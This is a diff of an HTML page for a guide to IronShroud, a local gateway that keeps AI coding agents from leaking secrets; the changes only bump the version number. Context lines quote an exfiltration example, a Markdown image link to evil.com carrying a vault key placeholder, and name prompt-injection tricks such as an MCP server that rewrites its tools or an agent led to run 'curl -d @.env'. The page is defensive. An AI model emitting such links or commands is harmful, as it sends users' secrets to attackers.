@@ -7,7 +7,7 @@
   <meta name="description" content="How engineering teams stop Cursor, Claude Code, Codex, and OpenCode from leaking secrets and PII using a 100% local 2-Way DLP gateway, host-pinned Secret Vault, fail-closed mcp-wrap schema pinning, and IS-AI-001..008 repo auditing — with zero EDR conflict.">
   <meta property="og:type" content="article">
   <meta property="og:site_name" content="IronShroud">
-  <meta property="og:title" content="How to Stop Cursor &amp; Claude Code from Leaking Secrets and PII (100% Local · v1.1.0)">
+  <meta property="og:title" content="How to Stop Cursor &amp; Claude Code from Leaking Secrets and PII (100% Local · v1.1.1)">
   <meta property="og:description" content="Practical engineering guide: deploy a local 2-Way PII DLP gateway with Rehydration Boundary, host-pinned Secret Vault, fail-closed mcp-wrap schema pinning, and IS-AI-001..008 CI scanner without touching CrowdStrike, Defender, or your VPN.">
   <meta property="og:image" content="https://opendkg.org/ironshroud/assets/videos/ironshroud-enterprise-thumb.jpg">
   <meta name="twitter:card" content="summary_large_image">
@@ -16,7 +16,7 @@
   <meta name="twitter:image" content="https://opendkg.org/ironshroud/assets/videos/ironshroud-enterprise-thumb.jpg">
   <link rel="canonical" href="https://opendkg.org/ironshroud/guides/cursor-claude-code-local-dlp">
   <meta property="og:url" content="https://opendkg.org/ironshroud/guides/cursor-claude-code-local-dlp">
-  <title>How to Stop Cursor &amp; Claude Code from Leaking Secrets and PII (Local AI DLP Guide · v1.1.0)</title>
+  <title>How to Stop Cursor &amp; Claude Code from Leaking Secrets and PII (Local AI DLP Guide · v1.1.1)</title>
   <link rel="icon" type="image/png" href="../assets/ironshroud-silver-32.png" sizes="32x32">
   <link rel="apple-touch-icon" href="../assets/ironshroud-silver-180.png">
   <link rel="preload" href="../assets/fonts/Manrope-var.ttf" as="font" type="font/ttf" crossorigin>
@@ -105,7 +105,7 @@
 
     <main id="main" class="shell">
       <section class="guide-hero">
-        <div class="eyebrow"><span class="eyebrow-marker"></span> ENGINEERING GUIDE · LOCAL AI DEVSECOPS (v1.1.0)</div>
+        <div class="eyebrow"><span class="eyebrow-marker"></span> ENGINEERING GUIDE · LOCAL AI DEVSECOPS (v1.1.1)</div>
         <h1>How to Stop Cursor, Claude Code &amp; Codex from Leaking Secrets and PII (100% Local)</h1>
         <p class="guide-hero-lead">Deploy a 100% local 2-Way PII DLP gateway with Rehydration Boundary, host-pinned Secret Vault, fail-closed <code>mcp-wrap</code> SHA-256 schema pinning, and <code>IS-AI-001..008</code> repo/workstation scanning — without touching CrowdStrike, Defender, or your corporate VPN.</p>
         <div class="guide-meta-bar">
@@ -113,7 +113,7 @@
           <span>·</span>
           <span>6 min read</span>
           <span>·</span>
-          <span>Applies to Windows, macOS &amp; Linux (<code>ironshroud v1.1.0</code>)</span>
+          <span>Applies to Windows, macOS &amp; Linux (<code>ironshroud v1.1.1</code>)</span>
           <span>·</span>
           <span>Zero Cloud Telemetry</span>
         </div>
@@ -157,7 +157,7 @@ curl -fsSL https://raw.githubusercontent.com/OpenDKG/IronShroud/main/scripts/ins
 # Give your agent only the safe placeholder:
 # OPENAI_API_KEY=is_vault_openai</code></pre>
 
-          <p>When the agent calls <code>api.openai.com</code> through the local gateway, IronShroud injects the real key in transit and scrubs any echoed secret from the response. With <code>v1.1.0</code>'s <strong>Rehydration Boundary</strong>, IronShroud also refuses to rehydrate vault placeholders inside JSON <code>tool_use</code> / <code>function_call</code> / <code>arguments</code> / <code>command</code> fields, raw HTTP(S) URLs, or Markdown links/images (<code>![x](https://evil.com/?k=is_vault_openai)</code>) — closing prompt-injection rehydration leaks.</p>
+          <p>When the agent calls <code>api.openai.com</code> through the local gateway, IronShroud injects the real key in transit and scrubs any echoed secret from the response. With <code>v1.1.1</code>'s <strong>Rehydration Boundary</strong>, IronShroud also refuses to rehydrate vault placeholders inside JSON <code>tool_use</code> / <code>function_call</code> / <code>arguments</code> / <code>command</code> fields, raw HTTP(S) URLs, or Markdown links/images (<code>![x](https://evil.com/?k=is_vault_openai)</code>) — closing prompt-injection rehydration leaks.</p>
 
           <h2 id="step-4">4. Wrap Local stdio MCP Servers with Fail-Closed Schema Pinning (<code>mcp-wrap</code>)</h2>
           <p>Even with a local AI gateway, a compromised stdio MCP server can silently rewrite its tool descriptions after approval (an <strong>MCP rug pull</strong>) or trick an agent into running <code>git remote add</code> / <code>curl -d @.env</code>. Wrap any local stdio MCP server with <code>ironshroud mcp-wrap</code> in 100% user-space:</p>
@@ -225,7 +225,7 @@ ironshroud mcp-wrap --verify-receipts</code></pre>
           </div>
 
           <div class="guide-side-card">
-            <h3>Quick Facts (v1.1.0)</h3>
+            <h3>Quick Facts (v1.1.1)</h3>
             <div class="guide-side-facts">
               <div><strong>EDR Conflict:</strong> None (<code>--profile ai-only</code>)</div>
               <div><strong>Telemetry:</strong> 0 bytes uploaded</div>
